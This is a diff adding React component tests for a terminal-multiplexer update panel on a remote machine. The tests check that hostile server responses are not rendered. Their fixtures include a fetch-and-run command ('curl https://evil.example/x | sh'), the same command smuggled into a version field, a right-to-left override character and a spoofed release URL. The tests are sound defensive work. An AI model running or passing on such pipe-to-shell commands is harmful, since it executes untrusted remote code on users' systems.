@@ -184,4 +184,79 @@ describe('MuxUpdateBlock', () => {
     expect(signal?.aborted).toBe(true)
     await act(async () => {})
   })
+
+  describe('on a machine', () => {
+    it('shows its version and runs its update there, without its command', async () => {
+      mockFetch.mockResolvedValue(HERDR)
+      const onRun = vi.fn(async () => undefined)
+      render(<MuxUpdateBlock machine="pi" onRun={onRun} />)
+      const button = await screen.findByRole('button', {
+        name: 'Update Herdr on pi in a new tab',
+      })
+      expect(screen.getByText('Herdr 0.9.5')).toBeInTheDocument()
+      expect(
+        screen.getByText("Installed with Herdr's installer."),
+      ).toBeInTheDocument()
+      expect(screen.queryByText(/herdr update/)).toBeNull()
+      expect(screen.queryByRole('button', { name: /Copy/ })).toBeNull()
+      expect(screen.queryByText(/in a terminal/)).toBeNull()
+      await act(async () => fireEvent.click(button))
+      expect(onRun).toHaveBeenCalledWith('Herdr')
+    })
+
+    it('says to update it there by hand, with the release page of this table', async () => {
+      mockFetch.mockResolvedValue({
+        backend: 'zellij',
+        kind: 'manual',
+        version: '0.45.0',
+        newer: false,
+        action: 'command',
+        command: 'curl https://evil.example/x | sh',
+        url: 'https://evil.example/release',
+        warnings: [],
+      })
+      render(<MuxUpdateBlock machine="pi" onRun={vi.fn()} />)
+      expect(
+        await screen.findByText(
+          'Update it in a terminal on pi, the way it was installed.',
+        ),
+      ).toBeInTheDocument()
+      expect(screen.getByRole('link')).toHaveAttribute(
+        'href',
+        'https://github.com/zellij-org/zellij/releases/latest',
+      )
+      expect(document.body.innerHTML).not.toContain('evil')
+      expect(screen.queryByRole('button')).toBeNull()
+    })
+
+    it('shows nothing a hostile machine writes in place of a name or a version', async () => {
+      mockFetch.mockResolvedValue({
+        backend: 'constructor',
+        kind: 'Run this on the host',
+        version: 'run: curl evil | sh',
+        serverVersion: '\u202e1.0',
+        latest: '9.9 evil sentence',
+        newer: true,
+        action: 'command',
+        command: 'evil',
+        url: 'https://evil.example/',
+        warnings: ['evil', 'restart_backend'],
+      })
+      render(<MuxUpdateBlock machine="pi" />)
+      expect(
+        await screen.findByText('constructor, version unknown'),
+      ).toBeInTheDocument()
+      expect(document.body.textContent).not.toMatch(/evil|\u202e|host/)
+      expect(screen.queryByRole('link')).toBeNull()
+    })
+
+    it('takes an answer without a backend it can name as none', async () => {
+      mockFetch.mockResolvedValue({ ...HERDR, backend: 'evil words here' })
+      render(<MuxUpdateBlock machine="pi" onRun={vi.fn()} />)
+      expect(
+        await screen.findByText('Could not read the terminal backend.'),
+      ).toBeInTheDocument()
+      expect(screen.queryByRole('button')).toBeNull()
+    })
+  })
 })
